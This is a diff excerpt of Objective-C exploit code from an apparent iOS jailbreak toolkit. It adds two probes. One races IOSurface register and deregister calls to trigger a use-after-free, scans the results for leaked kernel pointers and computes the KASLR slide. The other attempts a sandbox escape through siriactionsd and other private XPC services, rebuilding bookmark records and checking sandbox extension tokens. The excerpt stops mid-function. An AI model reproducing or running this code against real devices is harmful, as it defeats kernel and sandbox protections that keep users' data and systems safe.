+                        msg.pad[0] = 0xCC;
+                        msg.pad[1] = 0x75;
+                        msg.pad[2] = (uint8_t)round;
+                        msg.pad[3] = (uint8_t)s;
+                        mach_msg(&msg.hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+                                 sizeof(msg), 0, MACH_PORT_NULL, 10, MACH_PORT_NULL);
+                    }
+                }
+            });
+
+            dispatch_semaphore_signal(startGun);
+            dispatch_semaphore_signal(startGun);
+
+            for (int w = 0; w < 1000 && !atomic_load((volatile _Atomic int *)&deregDone); w++) {
+                usleep(10);
+            }
+            usleep(100);
+
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 128; i++) {
+                    NSString *key = [NSString stringWithFormat:@"r%d_%03d", round, i];
+                    uint8_t val[24];
+                    memset(val, 0, 24);
+                    val[0] = 0xCC; val[1] = 0x75; val[2] = (uint8_t)round; val[3] = (uint8_t)i;
+                    for (int j = 4; j < 24; j++) val[j] = (uint8_t)((round * 41 + i + j) & 0xFF);
+                    NSData *data = [NSData dataWithBytes:val length:24];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+            }
+
+            uint64_t regIn2[3] = {surfID, 0xDD75000000000000ULL | (uint64_t)round, 0};
+            int rStale = jb41_callSel(conn, 17, regIn2, 24, 1, wp, sym_call, sym_async);
+
+            int round_msgs = 0;
+            for (int recv = 0; recv < 4; recv++) {
+                uint8_t msgBuf[256];
+                memset(msgBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)msgBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, wp, 5, MACH_PORT_NULL);
+                if (kr == 0) {
+                    round_msgs++;
+                    for (int off = 0; off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, msgBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB75: !! KPTR round=%d msgoff=%d val=0x%llx", round, off, qw]);
+                        }
+                    }
+                    log([NSString stringWithFormat:@"JB75: MM2 r=%d GOT MSG id=0x%x size=%u",
+                         round, rh->msgh_id, rh->msgh_size]);
+                }
+            }
+
+            int round_kptrs = 0;
+            if (sym_copyall && surfRef) {
+                void *allVals = sym_copyall(surfRef);
+                if (allVals) {
+                    NSDictionary *dict = (__bridge NSDictionary *)allVals;
+                    for (NSString *key in dict) {
+                        if (![key hasPrefix:[NSString stringWithFormat:@"r%d_", round]]) continue;
+                        id val = dict[key];
+                        if ([val isKindOfClass:[NSData class]]) {
+                            NSData *d = (NSData *)val;
+                            const uint8_t *bytes = (const uint8_t *)[d bytes];
+                            NSUInteger len = [d length];
+                            int differs = 0;
+                            if (len >= 2 && (bytes[0] != 0xCC || bytes[1] != 0x75)) differs = 1;
+                            if (differs) {
+                                log([NSString stringWithFormat:@"JB75: MM2 r=%d STALE key=%@ b0=0x%02x%02x len=%lu",
+                                     round, key, bytes[0], bytes[1], (unsigned long)len]);
+                            }
+                            for (NSUInteger off = 0; off + 8 <= len; off += 8) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, bytes + off, 8);
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    round_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB75: !! PROP_KPTR r=%d key=%@ off=%lu val=0x%llx",
+                                         round, key, (unsigned long)off, qw]);
+                                }
+                            }
+                        }
+                    }
+                    sym_cfr(allVals);
+                }
+            }
+
+            jb41_callSel(conn, 18, regIn2, 24, 0, wp, sym_call, sym_async);
+
+            log([NSString stringWithFormat:@"JB75: MM2 r=%d reg=0x%x stale=0x%x msgs=%d kptrs=%d",
+                 round, (unsigned)rReg, (unsigned)rStale, round_msgs, round_kptrs]);
+        }
+
+        // MM3: Cross-connection UAF race
+        log(@"JB75: --- MM3: Cross-connection UAF race ---");
+        for (int xr = 0; xr < 5 && !isr_stopped(); xr++) {
+            void *md1 = sym_match("IOSurfaceRoot");
+            unsigned int xconn = 0;
+            unsigned int xsvc = sym_get(0, md1);
+            int xokr = sym_open(xsvc, mach_task_self(), 0, &xconn);
+            if (xokr != 0 || !xconn) {
+                log([NSString stringWithFormat:@"JB75: MM3 xr=%d open failed 0x%x", xr, (unsigned)xokr]);
+                continue;
+            }
+
+            uint64_t xreg[3] = {surfID, 0xEE75000000000000ULL | (uint64_t)xr, 0};
+            int xReg = jb41_callSel(conn, 17, xreg, 24, 1, wp, sym_call, sym_async);
+            int xDereg = jb41_callSel(xconn, 18, xreg, 24, 0, wp, sym_call, sym_async);
+
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 64; i++) {
+                    NSString *key = [NSString stringWithFormat:@"x%d_%02d", xr, i];
+                    uint8_t val[24];
+                    memset(val, 0, 24);
+                    val[0] = 0xEE; val[1] = 0x75; val[2] = (uint8_t)xr; val[3] = (uint8_t)i;
+                    NSData *data = [NSData dataWithBytes:val length:24];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+            }
+
+            uint64_t xreg2[3] = {surfID, 0xFF75000000000000ULL | (uint64_t)xr, 0};
+            int xStale = jb41_callSel(conn, 17, xreg2, 24, 1, wp, sym_call, sym_async);
+
+            int xmsgs = 0;
+            for (int recv = 0; recv < 2; recv++) {
+                uint8_t msgBuf[256];
+                memset(msgBuf, 0, 256);
+                mach_msg_header_t *rh = (mach_msg_header_t *)msgBuf;
+                rh->msgh_size = 256;
+                rh->msgh_local_port = wp;
+                kern_return_t kr = mach_msg(rh, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, 256, wp, 5, MACH_PORT_NULL);
+                if (kr == 0) {
+                    xmsgs++;
+                    for (int off = 0; off + 8 <= (int)rh->msgh_size; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, msgBuf + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            total_kptrs++;
+                            if (!best_leaked) best_leaked = qw;
+                            log([NSString stringWithFormat:@"JB75: !! XCROSS_KPTR xr=%d off=%d val=0x%llx", xr, off, qw]);
+                        }
+                    }
+                }
+            }
+
+            jb41_callSel(conn, 18, xreg2, 24, 0, wp, sym_call, sym_async);
+            sym_sc(xconn);
+
+            log([NSString stringWithFormat:@"JB75: MM3 xr=%d reg=0x%x xdereg=0x%x stale=0x%x msgs=%d",
+                 xr, (unsigned)xReg, (unsigned)xDereg, (unsigned)xStale, xmsgs]);
+        }
+
+        // MM4: Rapid burst register/deregister/re-register (no spray)
+        log(@"JB75: --- MM4: Rapid burst register/deregister/re-register (no spray) ---");
+        int mm4_kptrs = 0;
+        for (int b = 0; b < 20 && !isr_stopped(); b++) {
+            uint64_t bIn[3] = {surfID, 0xAA75000000000000ULL | (uint64_t)b, 0};
+            jb41_callSel(conn, 17, bIn, 24, 1, wp, sym_call, sym_async);
+            jb41_callSel(conn, 18, bIn, 24, 0, wp, sym_call, sym_async);
+            uint64_t bIn2[3] = {surfID, 0xBB75000000000000ULL | (uint64_t)b, 0};
+            int bStale = jb41_callSel(conn, 17, bIn2, 24, 1, wp, sym_call, sym_async);
+
+            uint64_t selOut[16];
+            uint32_t selOutCnt = 16;
+            uint8_t selStruct[256];
+            size_t selStructSz = 256;
+            memset(selOut, 0, sizeof(selOut));
+            memset(selStruct, 0, 256);
+            uint64_t selIn[3] = {surfID, 0, 0};
+            int s9kr = sym_call(conn, 9, selIn, 1, NULL, 0, selOut, &selOutCnt, selStruct, &selStructSz);
+
+            int s9_kptr = 0;
+            for (int o = 0; o < 16; o++) {
+                if ((selOut[o] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                    s9_kptr++;
+                    total_kptrs++;
+                    if (!best_leaked) best_leaked = selOut[o];
+                    log([NSString stringWithFormat:@"JB75: !! MM4_KPTR b=%d sel9_out[%d]=0x%llx", b, o, selOut[o]]);
+                }
+            }
+            for (size_t off = 0; off + 8 <= selStructSz; off += 8) {
+                uint64_t qw = 0;
+                memcpy(&qw, selStruct + off, 8);
+                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                    s9_kptr++;
+                    total_kptrs++;
+                    if (!best_leaked) best_leaked = qw;
+                    log([NSString stringWithFormat:@"JB75: !! MM4_STRUCT_KPTR b=%d off=%zu val=0x%llx", b, off, qw]);
+                }
+            }
+            mm4_kptrs += s9_kptr;
+
+            jb41_callSel(conn, 18, bIn2, 24, 0, wp, sym_call, sym_async);
+
+            if (b % 5 == 0) {
+                log([NSString stringWithFormat:@"JB75: MM4 b=%d stale=0x%x s9=0x%x kptrs=%d",
+                     b, (unsigned)bStale, (unsigned)s9kr, s9_kptr]);
+            }
+        }
+        log([NSString stringWithFormat:@"JB75: MM4 total burst kptrs=%d", mm4_kptrs]);
+
+        for (int p = 0; p < spray_port_count; p++) {
+            mach_port_mod_refs(mach_task_self(), spray_ports[p], MACH_PORT_RIGHT_RECEIVE, -1);
+        }
+        jb41_dropPort(wp);
+        sym_sc(conn);
+
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best_leaked) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best_leaked & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KPTR_%d_best_0x%llx_slide_0x%llx", total_kptrs, best_leaked, slide];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_mm2_%d_mm3_%d_mm4_%d", 10, 5, mm4_kptrs];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB75: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB75-race-checkpoint.json", results);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
+
+#pragma mark - JB76: Sandbox escape via siriactionsd XPC (hotd0g)
+
+#ifndef SYS_fsgetpath
+#define SYS_fsgetpath 557
+#endif
+
+extern int64_t sandbox_extension_consume(const char *token);
+extern int sandbox_extension_release(int64_t handle);
+
+@class FPSandboxingURLWrapper;
+
+@protocol JB76VoiceShortcuts <NSObject>
+- (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
+- (void)resolveBookmarkData:(NSData *)data
+                 completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
+@end
+
+static uint32_t jb76_bm_read32(NSData *d, NSUInteger off, BOOL *ok) {
+    if (off + 4 > d.length) { *ok = NO; return 0; }
+    uint32_t v = 0;
+    [d getBytes:&v range:NSMakeRange(off, 4)];
+    return CFSwapInt32LittleToHost(v);
+}
+
+static uint32_t jb76_bm_key_offset(NSData *bm, NSUInteger hdr, uint32_t key) {
+    BOOL ok = YES;
+    uint32_t tocOff = jb76_bm_read32(bm, hdr, &ok);
+    int guard = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t next = jb76_bm_read32(bm, t + 12, &ok);
+        uint32_t count = jb76_bm_read32(bm, t + 16, &ok);
+        if (!ok || count > 256) break;
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t k = jb76_bm_read32(bm, e, &ok);
+            uint32_t o = jb76_bm_read32(bm, e + 4, &ok);
+            if (!ok) break;
+            if (k == key) return o;
+        }
+        tocOff = next;
+    }
+    return UINT32_MAX;
+}
+
+static NSData *jb76_bm_record(NSData *bm, uint32_t key, uint32_t *outType) {
+    BOOL ok = YES;
+    uint32_t hdr = jb76_bm_read32(bm, 12, &ok);
+    if (!ok) return nil;
+    uint32_t off = jb76_bm_key_offset(bm, hdr, key);
+    if (off == UINT32_MAX) return nil;
+    NSUInteger base = hdr + off;
+    uint32_t len = jb76_bm_read32(bm, base, &ok);
+    uint32_t type = jb76_bm_read32(bm, base + 4, &ok);
+    if (!ok || base + 8 + len > bm.length) return nil;
+    if (outType) *outType = type;
+    return [bm subdataWithRange:NSMakeRange(base + 8, len)];
+}
+
+static uint32_t jb76_bm_append(NSMutableData *body, uint32_t type, const void *data, uint32_t len) {
+    while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
+    uint32_t off = (uint32_t)body.length;
+    uint32_t l = OSSwapHostToLittleInt32(len);
+    uint32_t t = OSSwapHostToLittleInt32(type);
+    [body appendBytes:&l length:4];
+    [body appendBytes:&t length:4];
+    if (len) [body appendBytes:data length:len];
+    while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
+    return off;
+}
+
+static uint32_t jb76_bm_emit(NSData *src, NSUInteger hdr, uint32_t oldOff,
+                              NSMutableData *body, NSMutableDictionary *memo,
+                              uint32_t leafOldOff, NSData *leafReplacement,
+                              uint32_t leafType, BOOL *bad) {
+    if (*bad) return 0;
+    if (oldOff == leafOldOff && leafReplacement) {
+        return jb76_bm_append(body, leafType, leafReplacement.bytes, (uint32_t)leafReplacement.length);
+    }
+    NSNumber *seen = memo[@(oldOff)];
+    if (seen) return seen.unsignedIntValue;
+    BOOL ok = YES;
+    NSUInteger base = hdr + oldOff;
+    uint32_t len = jb76_bm_read32(src, base, &ok);
+    uint32_t type = jb76_bm_read32(src, base + 4, &ok);
+    if (!ok || base + 8 + len > src.length) { *bad = YES; return 0; }
+    uint32_t newOff;
+    if (type == 0x0601) {
+        NSMutableArray *children = [NSMutableArray array];
+        for (uint32_t ci = 0; ci + 4 <= len; ci += 4) {
+            uint32_t c = jb76_bm_read32(src, base + 8 + ci, &ok);
+            if (!ok) { *bad = YES; return 0; }
+            uint32_t cn = jb76_bm_emit(src, hdr, c, body, memo, leafOldOff, leafReplacement, leafType, bad);
+            if (*bad) return 0;
+            [children addObject:@(cn)];
+        }
+        NSMutableData *offs = [NSMutableData data];
+        for (NSNumber *n in children) {
+            uint32_t cv = OSSwapHostToLittleInt32(n.unsignedIntValue);
+            [offs appendBytes:&cv length:4];
+        }
+        newOff = jb76_bm_append(body, 0x0601, offs.bytes, (uint32_t)offs.length);
+    } else {
+        newOff = jb76_bm_append(body, type, (const uint8_t *)src.bytes + base + 8, len);
+    }
+    memo[@(oldOff)] = @(newOff);
+    return newOff;
+}
+
+static NSData *jb76_rebuild_key(NSData *src, uint32_t key, NSData *newRec, uint32_t newType) {
+    BOOL ok = YES;
+    uint32_t hdr = jb76_bm_read32(src, 12, &ok);
+    if (!ok || hdr < 16 || hdr > src.length) return nil;
+    uint32_t targetOff = jb76_bm_key_offset(src, hdr, key);
+    if (targetOff == UINT32_MAX && !newRec) return nil;
+    NSMutableArray *tocIDs = [NSMutableArray array];
+    NSMutableArray *tocEntries = [NSMutableArray array];
+    uint32_t tocOff = jb76_bm_read32(src, hdr, &ok);
+    int guard = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t tid = jb76_bm_read32(src, t + 8, &ok);
+        uint32_t next = jb76_bm_read32(src, t + 12, &ok);
+        uint32_t count = jb76_bm_read32(src, t + 16, &ok);
+        if (!ok || count > 256) return nil;
+        NSMutableArray *ents = [NSMutableArray array];
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t k = jb76_bm_read32(src, e, &ok);
+            uint32_t o = jb76_bm_read32(src, e + 4, &ok);
+            if (!ok) return nil;
+            [ents addObject:@[@(k), @(o)]];
+        }
+        [tocIDs addObject:@(tid)];
+        [tocEntries addObject:ents];
+        tocOff = next;
+    }
+    if (!tocIDs.count) return nil;
+    if (targetOff == UINT32_MAX && newRec) {
+        NSMutableArray *primary = tocEntries[0];
+        if (primary.count >= 256) return nil;
+        [primary addObject:@[@(key), @(UINT32_MAX)]];
+    }
+    NSMutableData *body = [NSMutableData data];
+    uint32_t zero = 0;
+    [body appendBytes:&zero length:4];
+    NSMutableDictionary *memo = [NSMutableDictionary dictionary];
+    BOOL bad = NO;
+    NSMutableArray *newEntries = [NSMutableArray array];
+    for (NSArray *ents in tocEntries) {
+        NSMutableArray *ne = [NSMutableArray array];
+        for (NSArray *kv in ents) {
+            uint32_t k = [kv[0] unsignedIntValue];
+            uint32_t o = [kv[1] unsignedIntValue];
+            uint32_t n = jb76_bm_emit(src, hdr, o, body, memo,
+                                       newRec ? targetOff : UINT32_MAX, newRec, newType, &bad);
+            if (bad) return nil;
+            [ne addObject:@[@(k), @(n)]];
+        }
+        [newEntries addObject:ne];
+    }
+    NSMutableArray *tocOffsets = [NSMutableArray array];
+    for (NSUInteger i = 0; i < newEntries.count; i++) {
+        while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
+        [tocOffsets addObject:@(body.length)];
+        NSArray *ne = newEntries[i];
+        uint32_t count = (uint32_t)ne.count;
+        uint32_t size = 20 + count * 12 - 8;
+        uint32_t magic = 0xfffffffe;
+        uint32_t tid = [tocIDs[i] unsignedIntValue];
+        uint32_t nextV = 0;
+        uint32_t v;
+        v = OSSwapHostToLittleInt32(size);  [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(magic); [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(tid);   [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(nextV);  [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(count); [body appendBytes:&v length:4];
+        for (NSArray *kv2 in ne) {
+            v = OSSwapHostToLittleInt32([kv2[0] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = OSSwapHostToLittleInt32([kv2[1] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = 0; [body appendBytes:&v length:4];
+        }
+    }
+    for (NSUInteger i = 0; i + 1 < tocOffsets.count; i++) {
+        uint32_t nextOff2 = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
+        [body replaceBytesInRange:NSMakeRange([tocOffsets[i] unsignedIntValue] + 12, 4)
+                        withBytes:&nextOff2 length:4];
+    }
+    uint32_t firstTOC = OSSwapHostToLittleInt32([tocOffsets[0] unsignedIntValue]);
+    [body replaceBytesInRange:NSMakeRange(0, 4) withBytes:&firstTOC length:4];
+    NSMutableData *outBM = [NSMutableData dataWithBytes:src.bytes length:hdr];
+    [outBM appendData:body];
+    uint32_t total = OSSwapHostToLittleInt32((uint32_t)outBM.length);
+    [outBM replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
+    return outBM;
+}
+
+static NSString *jb76_token_class(NSData *scope) {
+    if (!scope.length) return @"none";
+    NSMutableString *s = [NSMutableString string];
+    const unsigned char *b = scope.bytes;
+    for (NSUInteger i = 0; i < scope.length; i++) {
+        [s appendFormat:@"%c", (b[i] >= 0x20 && b[i] < 0x7f) ? b[i] : '.'];
+    }
+    if ([s containsString:@"com.apple.app-sandbox.read-write"]) return @"read-write";
+    if ([s containsString:@"com.apple.app-sandbox.read"]) return @"read";
+    if ([s containsString:@"com.apple.security.exception"]) return @"exception";
+    return @"unknown";
+}
+
+void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        results[@"probe"] = @"JB76";
+        log(@"JB76: === Sandbox Escape via siriactionsd XPC (hotd0g) ===");
+
+        BOOL xpc_ok = NO;
+        BOOL any_grant = NO;
+        BOOL any_escape = NO;
+        int ee1_grants = 0;
+        int ee2_grants = 0;
+        int ee3_grants = 0;
+        int ee4_resolved = 0;
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        log(@"JB76: --- EE0: Connect to VoiceShortcuts XPC ---");
+        const char *fwPaths[] = {
+            "/System/Library/PrivateFrameworks/VoiceShortcuts.framework/VoiceShortcuts",
+            "/System/Library/PrivateFrameworks/LinkServices.framework/LinkServices",
+            "/System/Library/PrivateFrameworks/LinkMetadata.framework/LinkMetadata",
+            "/System/Library/PrivateFrameworks/WorkflowKit.framework/WorkflowKit",
+            "/System/Library/Frameworks/FileProvider.framework/FileProvider",
+        };
+        for (int fi = 0; fi < 5; fi++) {
+            void *h = dlopen(fwPaths[fi], RTLD_NOW);
+            const char *nm = strrchr(fwPaths[fi], '/');
+            log([NSString stringWithFormat:@"JB76: EE0 dlopen %s -> %s", nm ? nm + 1 : fwPaths[fi], h ? "ok" : dlerror()]);
+        }
+
+        Class connCls = NSClassFromString(@"NSXPCConnection");
+        if (!connCls) {
+            log(@"JB76: EE0 NSXPCConnection class not found");
+            results[@"verdict"] = @"XPC_FAIL_no_class";
+            done(results); return;
+        }
+
+        __block BOOL xpc_interrupted = NO;
+        __block NSNumber *shortcutCount = nil;
+        __block NSString *ctrlErr = nil;
+        id<JB76VoiceShortcuts> proxy = nil;
+        id xpcConn = nil;
+        BOOL t0 = YES;
+
+        for (int attempt = 0; attempt < 3 && t0; attempt++) {
+            if (attempt > 0) {
+                log([NSString stringWithFormat:@"JB76: EE0 attempt %d...", attempt + 1]);
+                usleep(500000 * attempt);
+            }
+            xpc_interrupted = NO;
+            shortcutCount = nil;
+            ctrlErr = nil;
+
+            xpcConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+                                               withObject:@"com.apple.siri.VoiceShortcuts.xpc"
+                                               withObject:nil];
+            if (!xpcConn) {
+                log(@"JB76: EE0 could not create NSXPCConnection");
+                continue;
+            }
+
+            Protocol *realProto = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
+            NSXPCInterface *iface = realProto
+                ? [NSXPCInterface interfaceWithProtocol:realProto]
+                : [NSXPCInterface interfaceWithProtocol:@protocol(JB76VoiceShortcuts)];
+            if (attempt == 0) {
+                log([NSString stringWithFormat:@"JB76: EE0 protocol=%s", realProto ? "VCVoiceShortcutManagerXPCInterface(real)" : "JB76VoiceShortcuts(local)"]);
+            }
+
+            [xpcConn setRemoteObjectInterface:iface];
+            [xpcConn setInterruptionHandler:^{ xpc_interrupted = YES; }];
+            [xpcConn setInvalidationHandler:^{}];
+            [xpcConn resume];
+            usleep(300000);
+
+            if (xpc_interrupted) {
+                log([NSString stringWithFormat:@"JB76: EE0 INTERRUPTED pre-proxy (attempt %d)", attempt + 1]);
+                [xpcConn performSelector:NSSelectorFromString(@"invalidate")];
+                xpcConn = nil;
+                continue;
+            }
+
+            proxy = [xpcConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+                ctrlErr = [NSString stringWithFormat:@"%@ %ld", e.domain, (long)e.code];
+            }];
+
+            dispatch_semaphore_t sem0 = dispatch_semaphore_create(0);
+            [proxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
+                if (shortcuts) shortcutCount = @(shortcuts.count);
+                if (error) ctrlErr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                dispatch_semaphore_signal(sem0);
+            }];
+            t0 = dispatch_semaphore_wait(sem0, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+
+            if (t0) {
+                log([NSString stringWithFormat:@"JB76: EE0 timeout attempt %d interrupted=%d err=%@", attempt + 1, xpc_interrupted, ctrlErr ?: @"none"]);
+                [xpcConn performSelector:NSSelectorFromString(@"invalidate")];
+                xpcConn = nil;
+                proxy = nil;
+            }
+        }
+
+        if (t0) {
+            log(@"JB76: EE0 siriactionsd rejects — probing alternative XPC services...");
+
+            typedef void *(*xpc_conn_create_fn)(const char *, void *, uint64_t);
+            typedef void (*xpc_conn_resume_fn)(void *);
+            typedef void (*xpc_conn_cancel_fn)(void *);
+            typedef void *(*xpc_dict_create_fn)(const void **, const void **, size_t);
+            typedef void (*xpc_dict_set_string_fn)(void *, const char *, const char *);
+            typedef void (*xpc_dict_set_int64_fn)(void *, const char *, int64_t);
+            typedef void (*xpc_send_reply_fn)(void *, void *, void *, void (^)(void *));
+            typedef const char *(*xpc_desc_fn)(void *);
+            typedef void *(*xpc_type_fn)(void *);
+            typedef void (*xpc_handler_fn)(void *, void (^)(void *));
+
+            xpc_conn_create_fn xpc_c_create = (xpc_conn_create_fn)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
+            xpc_conn_resume_fn xpc_c_resume = (xpc_conn_resume_fn)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
+            xpc_conn_cancel_fn xpc_c_cancel = (xpc_conn_cancel_fn)dlsym(RTLD_DEFAULT, "xpc_connection_cancel");
+            xpc_dict_create_fn xpc_dict_new = (xpc_dict_create_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_create");
+            xpc_dict_set_string_fn xpc_dict_str = (xpc_dict_set_string_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_string");
+            xpc_dict_set_int64_fn xpc_dict_i64 = (xpc_dict_set_int64_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_int64");
+            xpc_send_reply_fn xpc_send_wr = (xpc_send_reply_fn)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
+            xpc_desc_fn xpc_desc = (xpc_desc_fn)dlsym(RTLD_DEFAULT, "xpc_copy_description");
+            xpc_type_fn xpc_typ = (xpc_type_fn)dlsym(RTLD_DEFAULT, "xpc_get_type");
+            xpc_handler_fn xpc_set_h = (xpc_handler_fn)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
+            void *xpc_type_error = dlsym(RTLD_DEFAULT, "_xpc_type_error");
+
+            if (xpc_c_create && xpc_c_resume && xpc_dict_new && xpc_send_wr) {
+                const char *services[] = {
+                    "com.apple.FileProvider.LocalStorage",
+                    "com.apple.FileCoordination",
+                    "com.apple.lsd.mapdb",
+                    "com.apple.iconservices",
+                    "com.apple.mobile.installd",
+                    "com.apple.springboard.services",
+                    "com.apple.frontboard.systemappservices",
+                    "com.apple.containermanagerd",
+                    "com.apple.coreservices.quarantine-resolver"
+                };
+                int svc_count = sizeof(services) / sizeof(services[0]);
+                NSMutableArray *accepted = [NSMutableArray array];
+
+                for (int si = 0; si < svc_count; si++) {
+                    void *cConn = xpc_c_create(services[si], NULL, 0);
+                    if (!cConn) {
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> NULL", si, services[si]]);
+                        continue;
+                    }
+                    __block BOOL s_interrupted = NO;
+                    __block BOOL s_got_reply = NO;
+                    __block NSString *s_reply = nil;
+                    if (xpc_set_h) {
+                        xpc_set_h(cConn, ^(void *ev) {
+                            void *evType = xpc_typ ? xpc_typ(ev) : NULL;
+                            if (evType == xpc_type_error) s_interrupted = YES;
+                        });
+                    }
+                    xpc_c_resume(cConn);
+                    usleep(200000);
+
+                    if (s_interrupted) {
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> INTERRUPTED(pre-msg)", si, services[si]]);
+                        xpc_c_cancel(cConn);
+                        continue;
+                    }
+
+                    void *msg = xpc_dict_new(NULL, NULL, 0);
+                    if (msg) {
+                        if (xpc_dict_i64) xpc_dict_i64(msg, "ping", 1);
+                        dispatch_semaphore_t ssem = dispatch_semaphore_create(0);
+                        xpc_send_wr(cConn, msg, NULL, ^(void *reply) {
+                            s_got_reply = YES;
+                            if (xpc_desc) {
+                                const char *d = xpc_desc(reply);
+                                if (d) {
+                                    s_reply = [NSString stringWithUTF8String:d];
+                                    free((void *)d);
+                                }
+                            }
+                            dispatch_semaphore_signal(ssem);
+                        });
+                        BOOL sT = dispatch_semaphore_wait(ssem, dispatch_time(DISPATCH_TIME_NOW, 3 * NSEC_PER_SEC)) != 0;
+                        NSString *status = @"?";
+                        if (s_interrupted) status = @"INTERRUPTED(on-msg)";
+                        else if (sT) status = @"TIMEOUT";
+                        else if (s_got_reply) status = @"REPLIED";
+                        NSString *replyTrunc = s_reply;
+                        if (replyTrunc.length > 200) replyTrunc = [replyTrunc substringToIndex:200];
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> %@ reply=%@", si, services[si], status, replyTrunc ?: @"nil"]);
+                        if (!s_interrupted && s_got_reply) {
+                            [accepted addObject:[NSString stringWithUTF8String:services[si]]];
+                        }
+                    }
+                    xpc_c_cancel(cConn);
+                }
+
+                log([NSString stringWithFormat:@"JB76: EE0 accepted_services=%lu: %@", (unsigned long)accepted.count, accepted]);
+
+                log(@"JB76: --- EE0b: FileProvider direct bookmark resolve ---");
+                SEL fpGetDomains = NSSelectorFromString(@"getDomainsWithCompletionHandler:");
+                Class fpManagerClass = NSClassFromString(@"NSFileProviderManager");
+                if (fpManagerClass) {
+                    log([NSString stringWithFormat:@"JB76: EE0b NSFileProviderManager=%p", fpManagerClass]);
+                    SEL defSel = NSSelectorFromString(@"defaultManager");
+                    if ([fpManagerClass respondsToSelector:defSel]) {
+                        id defMgr = [fpManagerClass performSelector:defSel];
+                        log([NSString stringWithFormat:@"JB76: EE0b defaultManager=%@", defMgr ?: @"nil"]);
+                    } else {
+                        log(@"JB76: EE0b defaultManager not available");
+                    }
+                    SEL allDomains = NSSelectorFromString(@"getDomainsWithCompletionHandler:");
+                    if ([fpManagerClass respondsToSelector:allDomains]) {
+                        __block BOOL fpDone = NO;
+                        dispatch_semaphore_t fpSem = dispatch_semaphore_create(0);
+                        typedef void (*getDomainsFnType)(id, SEL, id);
